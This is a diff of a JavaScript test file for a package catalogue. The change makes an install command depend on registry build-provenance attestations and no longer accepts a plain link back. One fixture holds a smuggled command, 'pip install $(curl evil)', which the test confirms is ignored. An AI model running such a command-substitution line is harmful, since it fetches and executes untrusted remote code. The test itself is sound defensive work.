@@ -1,6 +1,6 @@
 import test from 'node:test';
 import assert from 'node:assert/strict';
-import { candidates, describe, linksTo, published, reusable, reuseOf } from '../scripts/bausteine.mjs';
+import { candidates, describe, published, reusable, reuseOf } from '../scripts/bausteine.mjs';
 import { blockRow, blocksFor, groupBlocks, licenceHint, useSection } from '../scripts/bausteinseiten.mjs';
 import { assemble } from '../scripts/build.mjs';
 import { createSearch, buildIndex } from '../mcp/search.mjs';
@@ -10,29 +10,34 @@ const NOW = Date.parse('2026-12-23T00:00:00Z');
 const fresh = { license: 'MIT', language: 'Python', pushed: '2026-12-01T00:00:00Z' };
 const entry = (id, more = {}) => ({ id, name: id, type: 'project', summary: `Was ${id} macht.`, tags: [], provider: { name: 'x', level: 'community' }, urls: { home: `https://github.com/me/${id}`, repo: `https://github.com/me/${id}` }, access: { auth: 'none' }, ...more });
 
-test('a package only counts if it names the very same repository', () => {
-  for (const yes of ['https://github.com/me/tool', 'git+https://github.com/Me/Tool.git', 'git@github.com:me/tool.git', 'https://github.com/me/tool#readme', 'https://github.com/me/tool/issues']) assert.ok(linksTo('me/tool', [yes]), yes);
-  for (const no of ['https://github.com/me/tool2', 'https://github.com/me/tool-fork', 'https://github.com/me/tool.js', 'https://github.com/you/tool', '', undefined]) assert.equal(linksTo('me/tool', [no]), false, String(no));
-});
-
 test('package names come from the manifests first, private packages are left out', () => {
   const found = candidates({ 'pyproject.toml': '[build-system]\nrequires = []\n[project]\nname = "zamg"\n', 'package.json': '{"name":"intern","private":true}' }, 'pip install -U andere\nnpx -y @me/server; pip install $(curl evil)');
   assert.deepEqual(found, [{ registry: 'pypi', name: 'zamg' }, { registry: 'pypi', name: 'andere' }, { registry: 'npm', name: '@me/server' }]);
 });
 
-test('an install command is only given when the registry links back', async () => {
-  const answers = {
-    'https://pypi.org/pypi/zamg/json': { info: { version: '0.8.0', project_urls: { Repository: 'https://github.com/me/zamg' } } },
-    'https://pypi.org/pypi/requests/json': { info: { version: '2', home_page: 'https://github.com/psf/requests' } },
-    'https://registry.npmjs.org/ris/latest': { version: '1.0.0', bin: { ris: 'x.js' }, repository: { url: 'git+https://github.com/alt/ris.git' } },
-    'https://api.github.com/repos/alt/ris': { full_name: 'me/ris' },
-  };
-  const load = async (url) => answers[url] ?? null;
-  assert.equal((await published('me/zamg', [{ registry: 'pypi', name: 'requests' }, { registry: 'pypi', name: 'zamg' }], load)).command, 'pip install zamg');
-  assert.equal(await published('me/zamg', [{ registry: 'pypi', name: 'requests' }], load), null);
-  // A repository that moved to a new owner still counts, and a program is started instead of added.
-  assert.equal((await published('me/ris', [{ registry: 'npm', name: 'ris' }], load)).command, 'npx ris');
-  assert.equal(await published('you/ris', [{ registry: 'npm', name: 'ris' }], load), null);
+const pypi = (name, repository, link = 'https://github.com/me/zamg') => ({
+  [`https://pypi.org/pypi/${name}/json`]: { info: { version: '0.8.0', project_urls: { Repository: link } }, urls: [{ filename: 'x.whl' }] },
+  ...(repository ? { [`https://pypi.org/integrity/${name}/0.8.0/x.whl/provenance`]: { attestation_bundles: [{ publisher: { kind: 'GitHub', repository } }] } } : {}),
+});
+const npm = (name, repository) => ({
+  [`https://registry.npmjs.org/${name}/latest`]: { version: '1.0.0', bin: { x: 'x.js' }, repository: { url: 'git+https://github.com/me/ris.git' }, dist: repository ? { attestations: {} } : {} },
+  [`https://registry.npmjs.org/-/npm/v1/attestations/${name}@1.0.0`]: { attestations: [{ predicateType: 'https://slsa.dev/provenance/v1', bundle: { dsseEnvelope: { payload: Buffer.from(JSON.stringify({ predicate: { buildDefinition: { externalParameters: { workflow: { repository } } } } })).toString('base64') } } }] },
+});
+const from = (answers) => async (url) => answers[url] ?? null;
+
+test('a package needs proof that this repository built it, a link back is not enough', async () => {
+  const ask = (repo, registry, name, answers) => published(repo, [{ registry, name }], from(answers));
+  assert.equal((await ask('me/zamg', 'pypi', 'zamg', pypi('zamg', 'Me/Zamg'))).command, 'pip install zamg');
+  // Somebody registers a free name and claims our repository: linked, but not built there.
+  assert.equal(await ask('me/zamg', 'pypi', 'zamg', pypi('zamg', null)), null);
+  assert.equal(await ask('me/zamg', 'pypi', 'zamg', pypi('zamg', 'boese/zamg')), null);
+  assert.equal((await ask('me/ris', 'npm', 'ris', npm('ris', 'https://github.com/me/ris'))).command, 'npx ris');
+  assert.equal(await ask('me/ris', 'npm', 'ris', npm('ris', null)), null);
+  assert.equal(await ask('me/ris', 'npm', 'ris', npm('ris', 'https://github.com/boese/ris')), null);
+  // Built before the repository moved to its new owner.
+  const moved = { ...npm('ris', 'https://github.com/alt/ris'), 'https://api.github.com/repos/alt/ris': { full_name: 'me/ris' } };
+  assert.equal((await ask('me/ris', 'npm', 'ris', moved)).command, 'npx ris');
+  assert.equal(await published('me/ris', [{ registry: 'npm', name: 'ris' }], async () => { throw new Error('offline'); }), null);
 });
 
 test('without a package the repository decides how it is used', () => {
@@ -61,7 +66,7 @@ const items = assemble([
   quelle,
   entry('tool', { name: 'Tool <b>', builds_on: ['quelle'], summary: 'Liest Abfahrten.' }),
   entry('app', { builds_on: ['quelle'], summary: 'Zeigt Abfahrten.' }),
-], {}, { tool: { ...fresh, pushed } }, { tool: { repo: 'me/tool', checked: '2026-12-23', kind: 'package', command: 'pip install tool', registry: 'PyPI', page: 'https://pypi.org/project/tool/' } });
+], {}, { tool: { ...fresh, pushed } }, { tool: { repo: 'me/tool', checked: '2026-12-23', kind: 'package', command: 'pip install tool', registry: 'PyPI', page: 'https://pypi.org/project/tool/', version: '1.0' } });
 const byId = new Map(items.map((e) => [e.id, e]));
 const esc = (s) => String(s).replace(/&/g, '&amp;').replace(/</g, '&lt;').replace(/"/g, '&quot;');
 const h = { esc, dateDe: () => '1.12.2026', codeBox: (label, text) => `<pre data-label="${label}">${esc(text)}</pre>` };
@@ -76,7 +81,7 @@ test('sources show the building blocks made for them, applications stay out', ()
   assert.match(blockRow(byId.get('tool'), byId, '../', h), /Nutzt <a href="..\/e\/quelle\/">/);
   assert.equal(blocksFor(byId.get('app'), byId, h), '');
   assert.equal(useSection(byId.get('app'), h), '');
-  assert.match(useSection(byId.get('tool'), h), /Das Paket verweist auf dieses Repository/);
+  assert.match(useSection(byId.get('tool'), h), /Laut PyPI aus genau diesem Repository gebaut/);
 });
 
 test('every building block stands in exactly one group', () => {
